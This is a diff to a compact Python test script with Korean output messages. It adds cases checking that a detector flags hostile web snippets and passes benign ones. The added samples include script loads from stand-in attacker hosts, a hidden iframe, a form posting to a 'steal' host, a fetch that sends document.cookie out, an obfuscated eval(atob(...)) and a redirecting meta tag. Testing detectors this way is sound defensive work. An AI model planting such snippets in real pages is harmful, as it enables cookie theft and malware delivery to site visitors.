@@ -19,4 +19,8 @@ for x in('AIza'+'b'*35,'ghp_'+'a'*36,'-----BEGIN PRIVATE KEY'):
     if not re.search(g.KEY,x):e+=1;print('놓침 7')
 m=lambda a,s:'<title>'+a+'</title>'+' '.join(s+c for c in '가나다라마바사아자차카타파하거너더러머버서어저처커터퍼허고노도로모보소오조초코토포호구누두루무부')
 if not g.over(m('조합 소식지','소식'),m('계약 브리핑','계약')) or g.over(m('조합 소식지','소식'),m('조합 소식지 만들기','계약')):e+=1;print('놓침 21')
-print('문 시험',len(BAD)+len(GOOD)+7,'틀림',e);raise SystemExit(1 if e else 0)
+for x in('<script src="https://evil.example/x.js">','<script src=//cdn.bad.top/a.js>','<iframe width=0 src="https://a.bad.io/p">','<form action="https://steal.example/c">','fetch("https://steal.example/?c="+document.cookie)','eval(atob("YWxlcnQoMSk="))','<meta http-equiv="refresh" content="0;url=https://fake.example/">','s.src="//x.bad.cc/m.js"'):
+    if not g.GD.find(x):e+=1;print('놓침 22',x)
+for x in('<script src="https://baroapp.kr/shared/gip-bug.js?v=6">','<a href="https://www.korea.kr/">정부</a>','fetch("/pay/x.json")'):
+    if g.GD.find(x):e+=1;print('잘못 잡음 22',x)
+print('문 시험',len(BAD)+len(GOOD)+18,'틀림',e);raise SystemExit(1 if e else 0)
